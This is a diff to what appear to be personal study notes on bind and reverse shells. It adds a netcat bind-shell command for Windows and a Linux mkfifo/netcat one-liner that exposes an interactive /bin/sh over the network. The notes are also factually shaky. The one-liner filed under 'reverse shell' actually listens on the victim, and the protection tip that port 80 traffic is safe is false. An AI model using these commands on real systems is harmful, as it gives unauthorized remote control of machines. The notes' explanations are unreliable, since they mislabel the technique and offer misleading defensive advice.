@@ -18,4 +18,10 @@ Bind shell: the listener is the victim
 1. nc.exe -l -p [port number] -e cmd.exe
 when used on the client, the client can see the documents from the server's machine
 
+protection from attack:
+- check connections from other devices (if it's port 80, you're fine)
+
 Reverse Shell: the listener is the attacker machine
+- (in linux)
+- rm -f /tmp/fifo; mkfifo /tmp/fifo; cat /tmp/fifo | /bin/sh -i 2>&1 | nc -l [port number]> /tmp/fifo
+__________________________________________________________________^ redirect std. error to std. out  
